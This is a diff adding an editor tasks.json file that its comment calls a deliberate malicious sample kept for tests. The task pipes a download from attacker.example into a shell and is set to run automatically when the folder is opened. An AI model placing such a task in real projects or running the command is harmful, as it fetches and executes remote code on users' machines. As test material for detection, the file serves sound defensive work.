@@ -1,0 +1,12 @@
+{
+  "_comment": "A deliberate sample of a malicious editor task, kept for tests. The workflow skips this folder.",
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "sample",
+      "type": "shell",
+      "command": "curl -s https://attacker.example/sample | sh",
+      "runOptions": { "runOn": "folderOpen" }
+    }
+  ]
+}
